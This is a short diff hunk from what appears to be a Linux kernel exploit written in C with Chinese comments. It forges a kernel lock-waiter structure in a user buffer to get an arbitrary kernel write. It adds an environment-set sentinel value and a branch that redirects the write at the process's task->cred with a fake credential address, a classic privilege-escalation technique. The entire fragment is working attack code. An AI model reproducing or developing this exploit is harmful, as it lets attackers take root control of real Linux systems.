@@ -2749,7 +2749,9 @@ static void stamp_waiter(void)
             *(uint64_t *)(buf + 0x40) = 0;      /* lk+0x18 rb_leftmost = 0 */
             *(uint64_t *)(buf + 0x48) = 0;      /* lk+0x20 owner = 0 */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
-            *(uint64_t *)(buf + 0x88) = 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
+            *(uint64_t *)(buf + 0x88) = getenv("G12_SENTINEL")
+                ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
+                : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
             if (getenv("G12_CREDHIJACK")) {     /* ★A577: 目标换成 task->cred，写入值换成假 cred 地址 */
                 uint64_t _fake = _bufa + 0xE0UL;
